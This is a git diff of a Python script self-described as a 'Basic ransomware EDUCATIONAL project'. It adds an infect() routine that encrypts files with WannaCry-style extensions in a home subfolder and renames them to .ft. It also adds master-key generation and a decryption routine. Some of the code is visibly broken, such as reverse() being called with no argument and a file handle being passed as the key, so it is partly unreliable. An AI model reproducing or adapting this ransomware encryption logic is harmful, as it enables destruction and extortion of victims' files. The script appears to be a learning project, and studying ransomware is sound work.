@@ -4,6 +4,8 @@ import sys
 from pathlib import Path
 from cryptography.fernet import Fernet
 
+
+MASTER_KEY_PATH = Path(".master.key")
 silence = False
 WANNACRY_EXTENSIONS = {
     ".der", ".pfx", ".key", ".crt", ".csr", ".p12", ".pem", ".odt", ".ott",
@@ -39,20 +41,50 @@ def print_success(success_msg: str):
 def print_alert(alert_msg: str):
     print(f"⚠️  {alert_msg}", file=sys.stderr)
 
-def encripter():
+def reverse(pwd: str):
+    with open(".master.key", "rb") as key:
+        secretkey = key.read()
+    if secretkey == pwd:
+        for file in home_path.iterdir():
+                if file.is_file():
+                    if file.suffix.lower() == ".ft":
+                        with open(file, "rb") as thefile:
+                            contents = thefile.read()
+                        content_decripted = Fernet(key).decrypt(contents)
+                        with open(file, "wb") as thefile:
+                            thefile.write(content_decripted)
+
+
+def infect():
+    key = Fernet(generate_key())
     home_path = Path.home() / "infection"
     for file in home_path.iterdir():
         if file.is_file():
-            if not silence:
-                print(f" path {file}")
+            if file.suffix.lower() in WANNACRY_EXTENSIONS:
+                with open(file, "rb") as thefile:
+                    contents = thefile.read()
+                content_encripted = Fernet(key).encrypt(contents)
+                with open(file, "wb") as thefile:
+                    thefile.write(content_encripted)
+                if not silence:
+                    print_alert(f"The {file} has been encrypted, enjoy the free day!")
+                file.rename(f"{file.absolute()}.ft")
 
+def generate_key() -> bytes:
+    if MASTER_KEY_PATH.exists():
+        return MASTER_KEY_PATH.read_bytes()
+    master = Fernet.generate_key()
+    MASTER_KEY_PATH.write_bytes(master)
+    os.chmod(MASTER_KEY_PATH, 0o600)
+    print(f"Key: {master}")
+    return master
 
 def main():
     global silence
     parser = argparse.ArgumentParser(description="Basic ransomware EDUCATIONAL project")
     parser.add_argument('-o', '-override', action='store_true', help="Override the safety check of enviroment")
-    parser.add_argument('-v', '-version', action='version', version='%(prog)s 0.1')
-    parser.add_argument('-r', '-reverse', nargs=1, help='Key for decrypt')
+    parser.add_argument('-v', '-version', action='version', version='%(prog)s 1.0')
+    parser.add_argument('-r', '-reverse', type=str, metavar="KEY", help='Key for decrypt')
     parser.add_argument('-s', '-silence', action='store_true' ,help="Silence the files encrypted during the process")
     args = parser.parse_args()
 
@@ -68,9 +100,10 @@ def main():
         if not answer.lower().strip() == "y":
             print_error("Use a VM!!!")
     if not args.r:
-        print("asd")
+        infect()
     else:
-        encripter()
+        reverse()
+        print_success("All done.")
 
 if __name__ == "__main__":
     try:
